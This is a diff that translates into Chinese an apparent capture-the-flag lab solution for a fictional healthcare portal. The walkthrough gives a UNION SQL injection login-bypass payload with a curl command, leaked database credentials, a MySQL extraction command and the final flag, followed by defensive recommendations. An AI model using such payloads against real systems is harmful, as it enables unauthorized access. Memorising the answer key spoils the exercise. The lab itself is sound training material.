@@ -1,93 +1,93 @@
-# Vertex Healthcare: SQL Injection to Shell
+# Vertex Healthcare：从 SQL 注入到 Shell
 
-## Overview
+## 场景概述
 
-Students perform a web application penetration test against Vertex Healthcare's provider portal. The main site appears to be a simple corporate marketing page, but robots.txt reveals a hidden login portal at `/portal/`. The login form is vulnerable to UNION-based SQL injection in the username field, allowing authentication bypass. After logging in, the dashboard exposes a first assessment token and leaks database credentials. Students then connect directly to the backend MySQL server to extract the second token.
+学员需要测试 Vertex Healthcare 的医疗服务提供方门户。主站看似简单的企业宣传页，但 robots.txt 会暴露位于 `/portal/` 的隐藏登录门户。登录表单的用户名字段存在基于 UNION 的 SQL 注入漏洞，可用于绕过认证。登录后，仪表盘显示第一个评估令牌，并泄露数据库凭据。学员再直接连接后端 MySQL 服务器，提取第二个令牌。
 
-This lab reinforces **SQL injection** as a core web exploitation skill; students must craft a UNION payload that matches the query's column structure to bypass authentication.
+本靶场强调 **SQL 注入**这一 Web 漏洞利用技能。学员必须构造与原查询列结构匹配的 UNION 注入，才能绕过认证。
 
-## Architecture
+## 架构
 
 ```
 ┌─────────────┐                    ┌─────────────┐
-│   Student    │ ──── HTTP:80 ───▶ │   webapp     │
-│   (Kali VM)  │                   │ (Flask app)  │
+│    学员      │ ──── HTTP:80 ───▶ │   webapp     │
+│ (Kali 虚拟机)│                   │ (Flask 应用) │
 │              │                   └──────┬───────┘
-│              │                          │ leaks DB creds
+│              │                          │ 泄露数据库凭据
 │              │                          ▼
 │              │ ── MySQL:3306 ──▶ ┌─────────────┐
-│              │  (direct access)  │  dbserver    │
+│              │   (直接访问)      │  dbserver    │
 └─────────────┘                    │ (MySQL 8.0)  │
                                    └──────────────┘
 ```
 
-**Flag parts:**
-- Part 1 (`sql1_un10n`): Displayed on the dashboard after SQL injection login bypass
-- Part 2 (`3xtr4ct`): Stored in the MySQL `audit_flags` table
+**Flag 片段：**
+- 片段 1（`sql1_un10n`）：通过 SQL 注入登录后显示在仪表盘上。
+- 片段 2（`3xtr4ct`）：存放于 MySQL 的 `audit_flags` 表中。
 
-## Solution Walkthrough
+## 解题步骤
 
-### Step 1: Initial Reconnaissance
+### 第 1 步：初步侦察
 
-Visit the website:
+访问网站：
 ```bash
 curl http://<webapp_ip>/
 ```
 
-Check robots.txt:
+检查 robots.txt：
 ```bash
 curl http://<webapp_ip>/robots.txt
 ```
 
-Output reveals hidden paths:
+输出暴露隐藏路径：
 ```
 Disallow: /portal/
 Disallow: /api/internal/
 Disallow: /backups/
 ```
 
-### Step 2: Discover the Login Portal
+### 第 2 步：发现登录门户
 
 ```bash
 curl http://<webapp_ip>/portal/
 ```
 
-A login form with username and password fields is presented.
+页面显示包含用户名和密码字段的登录表单。
 
-### Step 3: SQL Injection: UNION-Based Authentication Bypass
+### 第 3 步：使用 UNION SQL 注入绕过认证
 
-The login form sends a POST to `/portal/login`. The backend query is:
+登录表单向 `/portal/login` 发送 POST 请求。后端查询为：
 ```sql
 SELECT id, username, password, email FROM users WHERE username='$input' AND password='$pass'
 ```
 
-Craft a UNION injection that returns a controlled row. The injected username:
+构造返回自定义行的 UNION 注入。用户名字段输入：
 ```
 ' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -
 ```
 
-With the password field set to `Adm1n_V3rt3x#` (must match the password column in the injected row):
+密码字段输入 `Adm1n_V3rt3x#`（必须与注入行的 password 列一致）：
 
 ```bash
 curl -s -c cookies.txt -X POST http://<webapp_ip>/portal/login \
     -d "username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -&password=Adm1n_V3rt3x#" -L
 ```
 
-The application authenticates because the injected row's password field matches the submitted password.
+注入行的 password 列与提交的密码一致，因此应用会通过身份认证。
 
-### Step 4: Extract Token 1 from Dashboard
+### 第 4 步：从仪表盘提取令牌 1
 
-The dashboard displays system status including:
+仪表盘显示系统状态，其中包括：
 
-| Component | Value |
+| 组件 | 值 |
 |-----------|-------|
-| Assessment Token | `sql1_un10n` |
+| 评估令牌 | `sql1_un10n` |
 
-**Token 1:** `sql1_un10n`
+**令牌 1：** `sql1_un10n`
 
-### Step 5: Extract Database Credentials
+### 第 5 步：提取数据库凭据
 
-The dashboard's "Application Configuration" panel shows:
+仪表盘的“应用配置”面板显示：
 ```
 DB_HOST=vertex-db
 DB_PORT=3306
@@ -96,14 +96,14 @@ DB_USER=vtx_admin
 DB_PASS=Vtx_DB_R00t#
 ```
 
-### Step 6: Connect to MySQL and Extract Token 2
+### 第 6 步：连接 MySQL 并提取令牌 2
 
 ```bash
 mysql -h <dbserver_ip> -u vtx_admin -p'Vtx_DB_R00t#' vertex_portal \
     -e "SELECT * FROM audit_flags"
 ```
 
-Output:
+输出：
 ```
 +----+---------------------+------------------+
 | id | name                | value            |
@@ -115,37 +115,37 @@ Output:
 +----+---------------------+------------------+
 ```
 
-**Token 2:** `3xtr4ct`
+**令牌 2：** `3xtr4ct`
 
-### Step 7: Assemble Flag
+### 第 7 步：组合 Flag
 
 ```
 OCR{sql1_un10n_3xtr4ct}
 ```
 
-## Common Mistakes
+## 常见错误
 
-- **Skipping robots.txt.** The portal path is not linked from any public page. Always check robots.txt first.
-- **Using single-column injection.** The UNION must match the number of columns in the original SELECT (4 columns: id, username, password, email).
-- **Not matching the password.** The application checks that the password in the returned row matches the submitted password. Your UNION payload must include the same password you enter in the form.
-- **Trying parameterized injection techniques.** This is a classic string-concatenation vulnerability; use standard UNION syntax.
-- **Ignoring the config panel.** The leaked DB credentials on the dashboard are the key to accessing the database server directly.
-- **Using vtx_app instead of vtx_admin.** The vtx_app user only has SELECT on the users table; it cannot read audit_flags.
+- **跳过 robots.txt。** 公开页面没有门户链接，应先检查 robots.txt。
+- **只注入一列。** UNION 查询的列数必须与原 SELECT 一致，即 id、username、password、email 四列。
+- **密码不一致。** 应用会比较返回行中的密码与提交的密码；UNION 注入行必须包含表单中填写的同一密码。
+- **使用不适合此处的注入方式。** 这是典型的字符串拼接漏洞，应使用标准 UNION 语法。
+- **忽略配置面板。** 仪表盘泄露的数据库凭据是直接访问数据库服务器的关键。
+- **使用 vtx_app 而非 vtx_admin。** vtx_app 只对 users 表有 SELECT 权限，无法读取 audit_flags。
 
-## Technical Details
+## 技术细节
 
-- **Web Server:** Python Flask running on port 80 with MySQLdb connector
-- **Database:** MySQL 8.0 with two application users (vtx_app for limited access, vtx_admin for broader read access)
-- **Vulnerability:** UNION-based SQL injection via string formatting in login query
-- **Vulnerability Chain:** Information disclosure (robots.txt) → SQL injection (authentication bypass) → credential leakage (dashboard config) → database access (token extraction)
+- **Web 服务器：** Python Flask，监听 80 端口，使用 MySQLdb 连接器。
+- **数据库：** MySQL 8.0，两个应用用户：vtx_app 权限有限，vtx_admin 具有更广的读取权限。
+- **漏洞：** 登录查询使用字符串格式化，存在基于 UNION 的 SQL 注入。
+- **漏洞链：** 信息泄露（robots.txt）→ SQL 注入（绕过认证）→ 凭据泄露（仪表盘配置）→ 数据库访问（提取令牌）。
 
-## Defensive Recommendations
+## 防御建议
 
-- Always use parameterized queries (prepared statements); never build SQL with string formatting
-- Implement input validation and sanitization on all user inputs
-- Use a web application firewall (WAF) to detect and block common injection patterns
-- Follow the principle of least privilege for database accounts
-- Never display database credentials or connection strings in web interfaces
-- Use environment variables with proper access controls for sensitive configuration
-- Conduct regular code reviews and static analysis to catch injection vulnerabilities
-- Use robots.txt for SEO purposes only; it is not a security mechanism
+- 始终使用参数化查询（预处理语句），不要通过字符串格式化构造 SQL。
+- 对所有用户输入进行校验和适当处理。
+- 使用 Web 应用防火墙（WAF）检测并阻断常见注入模式。
+- 数据库账号遵循最小权限原则。
+- 不要在网页中展示数据库凭据或连接字符串。
+- 使用有访问控制的环境变量管理敏感配置。
+- 定期开展代码评审和静态分析，发现注入漏洞。
+- robots.txt 只用于搜索引擎管理，不能充当安全机制。
